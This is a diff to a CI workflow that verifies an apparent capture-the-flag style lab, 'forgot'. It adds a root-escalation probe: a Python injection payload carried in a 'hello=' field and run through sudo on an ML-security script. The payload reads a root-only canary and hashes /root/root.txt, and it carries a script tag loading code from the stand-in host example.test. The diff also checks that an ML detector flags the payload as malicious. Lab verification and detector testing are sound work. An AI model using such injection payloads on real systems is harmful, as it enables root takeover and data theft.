@@ -145,7 +145,7 @@ jobs:
           docker exec forgot-ci sh -c "printf '%s' 'TTP_FORGOT_ROOT_READ_OK' > /tmp/forgot-root-canary && chown root:root /tmp/forgot-root-canary && chmod 0400 /tmp/forgot-root-canary"
           docker exec --user diego forgot-ci sh -c 'test ! -r /tmp/forgot-root-canary'
           root_probe="$(cat <<'PAYLOAD'
-          hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0]+' TTP_ROOT_READ_CANARY '+open('/tmp/forgot-root-canary').read().strip())#<script src='http://example.test/xss.js'></script>
+          hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0]+' TTP_ROOT_READ_CANARY '+open('/tmp/forgot-root-canary').read().strip()+' TTP_ROOT_FLAG_SHA256 '+__import__('hashlib').sha256(open('/root/root.txt','rb').read()).hexdigest())#<script src='http://example.test/xss.js'></script>
           PAYLOAD
           )"
           curl -fsS -b /tmp/forgot-cookies.txt -c /tmp/forgot-cookies.txt \
@@ -161,6 +161,8 @@ jobs:
             diego@127.0.0.1 'sudo -n /opt/security/ml_security.py' > /tmp/forgot-root-review.log
           grep -Eq 'TTP_ROOT_CONTEXT[[:space:]]+0[[:space:]]+0[[:space:]]+0[[:space:]]+0' /tmp/forgot-root-review.log
           grep -Fq 'TTP_ROOT_READ_CANARY TTP_FORGOT_ROOT_READ_OK' /tmp/forgot-root-review.log
+          expected_root_sha="$(sha256sum labs/forgot/flags/root.txt | awk '{print $1}')"
+          grep -Fq "TTP_ROOT_FLAG_SHA256 $expected_root_sha" /tmp/forgot-root-review.log
       - name: Verify Host-header reset visitor and external attacker callback
         run: |
           set -euo pipefail
@@ -204,13 +206,18 @@ jobs:
           predictions = [int(model.predict(X)[0]) for model in models]
           score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),predictions))
           assert score >= .5, (score,predictions)
+          root_probe = "hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0]+' TTP_ROOT_READ_CANARY '+open('/tmp/forgot-root-canary').read().strip()+' TTP_ROOT_FLAG_SHA256 '+__import__('hashlib').sha256(open('/root/root.txt','rb').read()).hexdigest())#<script src='http://example.test/xss.js'></script>"
+          root_X = np.asarray([feature_vector(root_probe)], dtype=np.float64)
+          root_predictions = [int(model.predict(root_X)[0]) for model in models]
+          root_score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),root_predictions))
+          assert root_score >= .5, (root_score,root_predictions)
           benign = "Please review the account report and help center page."
           benign_X = np.asarray([feature_vector(benign)], dtype=np.float64)
           benign_predictions = [int(model.predict(benign_X)[0]) for model in models]
           benign_score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),benign_predictions))
           assert benign_score < .5, (benign_score,benign_predictions)
           print("TTP_TF_PARSER_PASS", parsed["hello"])
-          print("TTP_ML_GATE_PASS", score, "benign:", benign_score)
+          print("TTP_ML_GATE_PASS", score, "root_probe:", root_score, "benign:", benign_score)
           PY
           grep -q 'TTP_TF_PARSER_PASS 42' /tmp/forgot-tensorflow-ml.log
           grep -q 'TTP_ML_GATE_PASS' /tmp/forgot-tensorflow-ml.log
